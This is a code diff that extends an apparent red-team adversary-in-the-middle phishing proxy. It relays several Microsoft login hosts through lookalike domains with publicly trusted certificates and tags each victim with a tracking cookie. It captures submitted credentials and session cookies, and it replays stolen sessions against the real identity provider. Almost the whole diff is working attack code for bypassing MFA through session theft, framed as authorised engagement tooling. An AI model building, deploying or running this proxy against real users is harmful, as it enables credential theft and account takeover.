@@ -51,17 +51,75 @@ class ProxyConfig:
     keyfile: str = ""
     capture_bodies: bool = True
     upstream_verify: bool = True
+    # Real IdPs hop between hosts (login.microsoftonline.com ->
+    # account.activedirectory.windowsazure.com -> login.live.com ...).
+    # host_map pins each PUBLIC host to its real upstream origin, e.g.
+    # {"login.example.com": "https://login.microsoftonline.com", ...}.
+    # Requests arrive on the public host; the proxy forwards to the mapped
+    # upstream and rewrites every outbound reference back. Use a wildcard
+    # public cert (Let's Encrypt DNS-01) across all mapped hosts.
+    host_map: dict[str, str] = field(default_factory=dict)
+    trust_proxy: bool = False           # honour X-Forwarded-For (Caddy front)
+    behind_proxy: bool = False          # Caddy/nginx terminates LE TLS in front
 
 
-def ensure_cert(host: str, out_dir: str, *, days: int = 90) -> tuple[str, str]:
-    """Self-signed cert with SAN for the lookalike host (lab / internal DNS only)."""
+@dataclass
+class _UpCtx:
+    up_scheme: str
+    up_host: str
+    up_port: int
+    up_origin: str
+    up_netloc: str
+    pub_host: str
+    pub_origin: str
+
+
+def parse_host_map(spec: str) -> dict[str, str]:
+    """Parse 'login.example.com=https://host1,sts.example.com=https://host2'."""
+    out: dict[str, str] = {}
+    for part in (spec or "").split(","):
+        part = part.strip()
+        if not part:
+            continue
+        if "=" not in part:
+            raise ValueError(f"host-map entry needs host=upstream: {part!r}")
+        host, upstream = part.split("=", 1)
+        out[host.strip().lower()] = upstream.strip()
+    return out
+
+
+def _make_ctx(upstream: str, pub_host: str, pub_scheme: str, pub_port: int | None) -> _UpCtx:
+    up = urllib.parse.urlsplit(upstream)
+    scheme = up.scheme or "https"
+    port = up.port or (443 if scheme == "https" else 80)
+    netloc_parts = [up.hostname or ""]
+    if up.port and not ((scheme == "https" and up.port == 443) or (scheme == "http" and up.port == 80)):
+        netloc_parts.append(str(up.port))
+    netloc = ":".join(netloc_parts)
+    pub_netloc = pub_host
+    if pub_port and not ((pub_scheme == "https" and pub_port == 443)
+                         or (pub_scheme == "http" and pub_port == 80)):
+        pub_netloc = f"{pub_host}:{pub_port}"
+    return _UpCtx(scheme, up.hostname or "", port, f"{scheme}://{up.netloc}",
+                  netloc, pub_host, f"{pub_scheme}://{pub_netloc}")
+
+
+def ensure_cert(host: str | list[str], out_dir: str, *, days: int = 90) -> tuple[str, str]:
+    """Self-signed cert with SANs for the lookalike host(s) (lab / internal DNS).
+
+    Real deployments need a publicly trusted cert — use Let's Encrypt via
+    Caddy in front (`--behind-proxy`) or certbot; this is the lab fallback.
+    """
+    hosts = [host] if isinstance(host, str) else list(host)
+    primary = hosts[0].lstrip("*.") or "localhost"
+    first = hosts[0]
     os.makedirs(out_dir, exist_ok=True)
-    cert_path = os.path.join(out_dir, f"{host}.crt")
-    key_path = os.path.join(out_dir, f"{host}.key")
+    cert_path = os.path.join(out_dir, f"{primary}.crt")
+    key_path = os.path.join(out_dir, f"{primary}.key")
     if os.path.exists(cert_path) and os.path.exists(key_path):
         return cert_path, key_path
     key = rsa.generate_private_key(public_exponent=65537, key_size=2048)
-    subject = issuer = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, host)])
+    subject = issuer = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, primary)])
     cert = (
         x509.CertificateBuilder()
         .subject_name(subject)
@@ -70,7 +128,7 @@ def ensure_cert(host: str, out_dir: str, *, days: int = 90) -> tuple[str, str]:
         .serial_number(x509.random_serial_number())
         .not_valid_before(dt.datetime.now(dt.timezone.utc) - dt.timedelta(days=1))
         .not_valid_after(dt.datetime.now(dt.timezone.utc) + dt.timedelta(days=days))
-        .add_extension(x509.SubjectAlternativeName([x509.DNSName(host)]), critical=False)
+        .add_extension(x509.SubjectAlternativeName([x509.DNSName(h) for h in hosts]), critical=False)
         .add_extension(x509.BasicConstraints(ca=True, path_length=None), critical=True)
         .sign(key, hashes.SHA256())
     )
@@ -102,7 +160,13 @@ class Proxy:
         pub = urllib.parse.urlsplit(cfg.public_base)
         self.pub_host = pub.hostname or "localhost"
         self.pub_port = pub.port
+        self.pub_scheme = pub.scheme or "https"
         self.pub_origin = f"{pub.scheme}://{pub.netloc}" if pub.netloc else cfg.public_base.rstrip("/")
+        self._default_ctx = _make_ctx(cfg.upstream, self.pub_host, self.pub_scheme, self.pub_port)
+        self._host_ctxs: dict[str, _UpCtx] = {}
+        for pub_host, up_url in (cfg.host_map or {}).items():
+            self._host_ctxs[pub_host.strip().lower()] = _make_ctx(
+                up_url, pub_host.strip().lower(), self.pub_scheme, self.pub_port)
         self.jars: dict[str, dict[str, str]] = {}
         self.lock = threading.Lock()
         self.engagement_id = 0
@@ -119,11 +183,17 @@ class Proxy:
             raise ValueError("certfile and keyfile must be supplied together")
         if cfg.certfile and cfg.keyfile:
             self.ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+            self.ctx.minimum_version = ssl.TLSVersion.TLSv1_2
+            with __import__("contextlib").suppress(Exception):
+                self.ctx.set_alpn_protocols(["http/1.1"])
             self.ctx.load_cert_chain(cfg.certfile, cfg.keyfile)
         else:
             self.ctx = None
-            if pub.scheme == "https":
-                raise ValueError("public_base is https but no cert/key configured; refusing plaintext fallback")
+            if pub.scheme == "https" and not cfg.behind_proxy:
+                raise ValueError(
+                    "public_base is https but no cert/key configured; refusing plaintext fallback. "
+                    "Supply a cert (--cert/--key, Let's Encrypt via certbot), or run behind "
+                    "Caddy/nginx TLS termination with --behind-proxy.")
 
     # ------------------------------------------------------------------ server
     def make_server(self) -> socketserver.ThreadingTCPServer:
@@ -214,28 +284,71 @@ class Proxy:
         body = self._read_exact(rfile, length) if length else b""
         return method, path, version, headers, body
 
+    # ------------------------------------------------------------------ routing
+    def _all_ctxs(self) -> list[_UpCtx]:
+        seen: dict[str, _UpCtx] = {self._default_ctx.up_origin: self._default_ctx}
+        for c in self._host_ctxs.values():
+            seen.setdefault(c.up_origin, c)
+        return list(seen.values())
+
+    def _ctx_for(self, headers: dict[str, str]) -> _UpCtx:
+        host = (headers.get("host") or "").split(":", 1)[0].strip().lower()
+        if host in self._host_ctxs:
+            return self._host_ctxs[host]
+        return self._default_ctx
+
+    def _jar_key(self, addr, headers: dict[str, str]) -> str:
+        """Per-victim jar identity.
+
+        Corporate NAT collapses every victim behind one egress IP, so IP-keyed
+        jars merge strangers' sessions. The entry link (/t/<token>) binds a
+        token cookie on first hit; that token keys the jar from then on.
+        """
+        for part in (headers.get("cookie") or "").split(";"):
+            if "=" in part:
+                k, v = part.split("=", 1)
+                if k.strip() == "segf_aitm" and v.strip():
+                    return v.strip()
+        if self.cfg.trust_proxy:
+            xff = (headers.get("x-forwarded-for") or "").split(",", 1)[0].strip()
+            if xff:
+                return xff
+        return addr[0]
+
     # ------------------------------------------------------------------ proxying
     def _one(self, conn: ssl.SSLSocket, rfile, addr, method: str, path: str, version: str,
              headers: dict[str, str], body: bytes) -> None:
+        ctx = self._ctx_for(headers)
+        jar_key = self._jar_key(addr, headers)
+        # Entry link: /t/<token>[/rest] binds the victim token, then the
+        # remainder is proxied to the IdP root.
+        entry_token = ""
+        m = __import__("re").match(r"^/t/([a-z0-9]{8,})(/.*)?$", path.split("?", 1)[0])
+        if m and self.cfg.campaign:
+            entry_token = m.group(1)
+            jar_key = entry_token
+            rest = m.group(2) or "/"
+            qs = path.split("?", 1)[1] if "?" in path else ""
+            path = rest + (f"?{qs}" if qs else "")
         if headers.get("upgrade", "").lower() == "websocket":
-            self._websocket(conn, rfile, method, path, headers)
+            self._websocket(conn, rfile, method, path, headers, ctx)
             return
         ctype = headers.get("content-type", "")
         if self.cfg.capture_bodies and body and ("form" in ctype or "json" in ctype):
-            self._capture_body(addr, method, path, headers, body)
-        self._capture_cookies(addr, headers.get("cookie", ""), path)
+            self._capture_body(jar_key, method, path, headers, body)
+        self._capture_cookies(jar_key, headers.get("cookie", ""), path)
 
         upstream_headers = {k: v for k, v in headers.items() if k not in HOP_BY_HOP}
-        upstream_headers["host"] = urllib.parse.urlsplit(self.cfg.upstream).netloc
+        upstream_headers["host"] = ctx.up_netloc
         upstream_headers["accept-encoding"] = "identity"
         upstream_headers["connection"] = "keep-alive"
         for hname in ("origin", "referer"):
             if hname in upstream_headers:
-                upstream_headers[hname] = upstream_headers[hname].replace(
-                    self.pub_origin, self.up_origin)
+                for c in self._all_ctxs():
+                    upstream_headers[hname] = upstream_headers[hname].replace(c.pub_origin, c.up_origin)
 
         try:
-            status, rheaders, rbody, raw_headers = self._forward(method, path, upstream_headers, body)
+            status, rheaders, rbody, raw_headers = self._forward(method, path, upstream_headers, body, ctx)
         except Exception as exc:
             log().warn("aitm", f"upstream forward failed for {path}: {exc}", ip=addr[0])
             try:
@@ -243,24 +356,29 @@ class Proxy:
             except OSError:
                 pass
             return
-        self._capture_set_cookies(addr, raw_headers, path)
+        self._capture_set_cookies(jar_key, raw_headers, path)
 
         no_body = method.upper() == "HEAD" or status in (204, 304)
         upstream_length = next((v for k, v in rheaders if k.lower() == "content-length"), None)
         if not no_body:
-            rbody = self._rewrite_body(rbody, rheaders)
+            rbody = self._rewrite_body(rbody, rheaders, ctx)
         out_headers: list[tuple[str, str]] = []
         for k, v in rheaders:
             lk = k.lower()
             if lk in HOP_BY_HOP:
                 continue
             if lk == "location":
-                v = self._rewrite_url(v)
+                v = self._rewrite_url(v, ctx)
             elif lk == "refresh":
-                v = v.replace(self.up_origin, self.pub_origin)
+                for c in self._all_ctxs():
+                    v = v.replace(c.up_origin, c.pub_origin)
             elif lk == "set-cookie":
-                v = self._rewrite_cookie(v)
+                v = self._rewrite_cookie(v, ctx)
             out_headers.append((k, v))
+        if entry_token:
+            secure = "; Secure" if ctx.pub_origin.startswith("https") else ""
+            out_headers.append(("Set-Cookie",
+                                f"segf_aitm={entry_token}; Path=/; HttpOnly; SameSite=Lax{secure}"))
         length_value = upstream_length if (no_body and upstream_length is not None) else str(len(rbody))
         out_headers.append(("Content-Length", length_value))
         out_headers.append(("Connection", "keep-alive"))
@@ -277,12 +395,13 @@ class Proxy:
             pass
 
     def _forward(self, method: str, path: str, headers: dict[str, str],
-                 body: bytes) -> tuple[int, list[tuple[str, str]], bytes, list[tuple[str, str]]]:
-        cls = http.client.HTTPSConnection if self.up_scheme == "https" else http.client.HTTPConnection
+                 body: bytes, ctx: _UpCtx | None = None) -> tuple[int, list[tuple[str, str]], bytes, list[tuple[str, str]]]:
+        ctx = ctx or self._default_ctx
+        cls = http.client.HTTPSConnection if ctx.up_scheme == "https" else http.client.HTTPConnection
         kwargs = {"timeout": 45}
-        if self.up_scheme == "https" and not self.cfg.upstream_verify:
+        if ctx.up_scheme == "https" and not self.cfg.upstream_verify:
             kwargs["context"] = ssl._create_unverified_context()
-        conn = cls(self.up_host, self.up_port, **kwargs)
+        conn = cls(ctx.up_host, ctx.up_port, **kwargs)
         try:
             conn.request(method, path, body=body or None, headers=headers)
             resp = conn.getresponse()
@@ -292,20 +411,22 @@ class Proxy:
         finally:
             conn.close()
 
-    def _websocket(self, conn, rfile, method: str, path: str, headers: dict[str, str]) -> None:
+    def _websocket(self, conn, rfile, method: str, path: str, headers: dict[str, str],
+                   ctx: _UpCtx | None = None) -> None:
         """Blind byte relay after the 101 handshake — keeps SPAs working.
 
         The request stream is unbuffered, so no client frames can be stranded
         in a Python-level buffer when we switch to raw recv.
         """
-        ctx = ssl.create_default_context()
+        ctx = ctx or self._default_ctx
+        tctx = ssl.create_default_context()
         if not self.cfg.upstream_verify:
-            ctx.check_hostname = False
-            ctx.verify_mode = ssl.CERT_NONE
-        up = ctx.wrap_socket(socket.create_connection((self.up_host, self.up_port), timeout=30),
-                             server_hostname=self.up_host)
+            tctx.check_hostname = False
+            tctx.verify_mode = ssl.CERT_NONE
+        up = tctx.wrap_socket(socket.create_connection((ctx.up_host, ctx.up_port), timeout=30),
+                              server_hostname=ctx.up_host)
         fwd_headers = dict(headers)
-        fwd_headers["host"] = urllib.parse.urlsplit(self.cfg.upstream).netloc
+        fwd_headers["host"] = ctx.up_netloc
         req = [f"{method} {path} HTTP/1.1\r\n"]
         for k, v in fwd_headers.items():
             req.append(f"{k}: {v}\r\n")
@@ -328,20 +449,23 @@ class Proxy:
                 conn.settimeout(60)
 
     # ------------------------------------------------------------------ rewriting
-    def _rewrite_url(self, url: str) -> str:
-        if url.startswith(self.up_origin):
-            return self.pub_origin + url[len(self.up_origin):]
+    def _rewrite_url(self, url: str, ctx: _UpCtx | None = None) -> str:
+        ctx = ctx or self._default_ctx
+        for c in self._all_ctxs():
+            if url.startswith(c.up_origin):
+                return c.pub_origin + url[len(c.up_origin):]
         parsed = urllib.parse.urlsplit(url)
-        up = urllib.parse.urlsplit(self.cfg.upstream)
-        default_port = 443 if (parsed.scheme or up.scheme) == "https" else 80
-        if (parsed.hostname or "").lower() == (up.hostname or "").lower() and \
-                (parsed.port or default_port) == self.up_port:
-            pub_netloc = urllib.parse.urlsplit(self.pub_origin).netloc
-            return urllib.parse.urlunsplit((parsed.scheme or self.pub_origin.split("://")[0],
-                                            pub_netloc, parsed.path, parsed.query, parsed.fragment))
+        default_port = 443 if (parsed.scheme or "https") == "https" else 80
+        for c in self._all_ctxs():
+            if (parsed.hostname or "").lower() == c.up_host.lower() and \
+                    (parsed.port or default_port) == c.up_port:
+                pub_netloc = urllib.parse.urlsplit(c.pub_origin).netloc
+                return urllib.parse.urlunsplit((parsed.scheme or self.pub_scheme,
+                                                pub_netloc, parsed.path, parsed.query, parsed.fragment))
         return url
 
-    def _rewrite_cookie(self, cookie: str) -> str:
+    def _rewrite_cookie(self, cookie: str, ctx: _UpCtx | None = None) -> str:
+        ctx = ctx or self._default_ctx
         parts = [p.strip() for p in cookie.split(";") if p.strip()]
         if not parts:
             return cookie
@@ -357,12 +481,12 @@ class Proxy:
             if low.startswith("domain="):
                 if is_host_prefixed:
                     continue  # __Host- forbids the Domain attribute
-                out.append(f"Domain={self.pub_host}")
+                out.append(f"Domain={ctx.pub_host}")
             elif low == "secure":
-                if is_secure_prefixed or self.pub_origin.startswith("https"):
+                if is_secure_prefixed or ctx.pub_origin.startswith("https"):
                     out.append(p)
                 # otherwise drop Secure on a plain-HTTP lab proxy (non-prefixed only)
-            elif low.startswith("samesite=none") and not self.pub_origin.startswith("https") \
+            elif low.startswith("samesite=none") and not ctx.pub_origin.startswith("https") \
                     and not is_secure_prefixed:
                 out.append("SameSite=Lax")
             else:
@@ -371,7 +495,8 @@ class Proxy:
             out.append("Path=/")
         return "; ".join(out)
 
-    def _rewrite_body(self, body: bytes, headers: list[tuple[str, str]]) -> bytes:
+    def _rewrite_body(self, body: bytes, headers: list[tuple[str, str]],
+                      ctx: _UpCtx | None = None) -> bytes:
         ctype = next((v for k, v in headers if k.lower() == "content-type"), "").lower()
         encoding = next((v for k, v in headers if k.lower() == "content-encoding"), "").lower()
         if encoding and encoding != "identity":
@@ -379,22 +504,25 @@ class Proxy:
         if not body or not any(t in ctype for t in ("text/html", "javascript", "json", "text/css")):
             return body
         text = body.decode("utf-8", errors="replace")
-        up = urllib.parse.urlsplit(self.cfg.upstream)
-        candidates = {
-            self.cfg.upstream.rstrip("/"): self.pub_origin,
-            f"{up.scheme}://{up.netloc}": self.pub_origin,
-            f"//{up.netloc}": f"//{urllib.parse.urlsplit(self.pub_origin).netloc}",
-            # JSON-escaped forms: https:\/\/host
-            self.up_origin.replace("/", "\\/"): self.pub_origin.replace("/", "\\/"),
-            f"//{up.netloc}".replace("/", "\\/"): f"//{urllib.parse.urlsplit(self.pub_origin).netloc}".replace("/", "\\/"),
-        }
-        for a, b in candidates.items():
+        candidates: dict[str, str] = {}
+        for c in self._all_ctxs():
+            up = urllib.parse.urlsplit(c.up_origin)
+            candidates.update({
+                c.up_origin: c.pub_origin,
+                f"//{up.netloc}": f"//{urllib.parse.urlsplit(c.pub_origin).netloc}",
+                # JSON-escaped forms: https:\/\/host
+                c.up_origin.replace("/", "\\/"): c.pub_origin.replace("/", "\\/"),
+                f"//{up.netloc}".replace("/", "\\/"):
+                    f"//{urllib.parse.urlsplit(c.pub_origin).netloc}".replace("/", "\\/"),
+            })
+        # Longest keys first so a mapped origin wins over a bare //host prefix.
+        for a, b in sorted(candidates.items(), key=lambda kv: -len(kv[0])):
             if a and a != b:
                 text = text.replace(a, b)
         return text.encode("utf-8")
 
     # ------------------------------------------------------------------ capture
-    def _capture_body(self, addr, method: str, path: str, headers: dict[str, str], body: bytes) -> None:
+    def _capture_body(self, jar_key: str, method: str, path: str, headers: dict[str, str], body: bytes) -> None:
         text = body.decode("utf-8", errors="replace")[:8000]
         kind = "form"
         if "json" in headers.get("content-type", ""):
@@ -405,30 +533,35 @@ class Proxy:
             return
         with self.lock:
             self.store.event("INFO", "aitm", f"{kind} body captured",
-                             {"path": path, "ip": addr[0], "body": text[:2000]})
+                             {"path": path, "jar": jar_key, "body": text[:2000]})
         if self._campaign_id():
-            self.store.add_capture(self._campaign_id(), f"aitm_{kind}", {"path": path, "body": text},
-                                   ip=addr[0], ua=headers.get("user-agent", ""))
-        log().info("aitm", f"captured {kind} body on {path}", ip=addr[0])
+            is_token = bool(__import__("re").fullmatch(r"[a-z0-9]{8,}", jar_key or ""))
+            self.store.add_capture(self._campaign_id(), f"aitm_{kind}",
+                                   {"path": path, "body": text, "jar": jar_key},
+                                   token_=jar_key if is_token else None,
+                                   ip=jar_key, ua=headers.get("user-agent", ""))
+        log().info("aitm", f"captured {kind} body on {path}", ip=jar_key)
 
-    def _capture_cookies(self, addr, cookie_header: str, path: str) -> None:
+    def _capture_cookies(self, jar_key: str, cookie_header: str, path: str) -> None:
         if not cookie_header:
             return
         with self.lock:
-            jar = self.jars.setdefault(addr[0], {})
+            jar = self.jars.setdefault(jar_key, {})
             for part in cookie_header.split(";"):
                 if "=" in part:
                     k, v = part.split("=", 1)
                     k, v = k.strip(), v.strip()
+                    if k == "segf_aitm":
+                        continue  # our own binding cookie, never part of the IdP jar
                     if v:
                         jar[k] = v
                     else:
                         jar.pop(k, None)
 
-    def _capture_set_cookies(self, addr, headers: list[tuple[str, str]], path: str) -> None:
+    def _capture_set_cookies(self, jar_key: str, headers: list[tuple[str, str]], path: str) -> None:
         snapshot: dict[str, str] | None = None
         with self.lock:
-            jar = self.jars.setdefault(addr[0], {})
+            jar = self.jars.setdefault(jar_key, {})
             changed = False
             for k, v in headers:
                 if k.lower() != "set-cookie":
@@ -449,12 +582,14 @@ class Proxy:
             if changed and jar:
                 snapshot = dict(jar)
         if snapshot is not None:
-            log().info("aitm", "session cookies updated", ip=addr[0],
+            log().info("aitm", "session cookies updated", ip=jar_key,
                        names=list(snapshot)[:8], path=path)
             if self._campaign_id():
+                is_token = bool(__import__("re").fullmatch(r"[a-z0-9]{8,}", jar_key or ""))
                 self.store.add_capture(self._campaign_id(), "aitm_cookies",
-                                       {"path": path, "cookies": snapshot},
-                                       ip=addr[0])
+                                       {"path": path, "cookies": snapshot, "jar": jar_key},
+                                       token_=jar_key if is_token else "",
+                                       ip=jar_key)
 
     def _campaign_id(self) -> int | None:
         if not self.cfg.campaign:
@@ -464,7 +599,8 @@ class Proxy:
 
     # ------------------------------------------------------------------ replay
     def replay(self, ip: str, url: str | None = None, timeout: float = 20.0) -> dict[str, Any]:
-        """Use a captured cookie jar against the real IdP to confirm session validity.
+        """Use a captured cookie jar (keyed by victim token or source IP) against
+        the real IdP to confirm session validity.
 
         This is the impact evidence for the report: an authenticated request made
         with the stolen session, from an authorized test host, scoped to the RoE.
@@ -474,7 +610,7 @@ class Proxy:
         with self.lock:
             jar = dict(self.jars.get(ip) or {})
         if not jar:
-            return {"ok": False, "reason": "no cookie jar for that source IP"}
+            return {"ok": False, "reason": "no cookie jar for that key (token or source IP)"}
         target = url or self.cfg.upstream
         r = requests.get(target, cookies=jar, timeout=timeout, allow_redirects=True,
                          headers={"User-Agent": "Mozilla/5.0"})
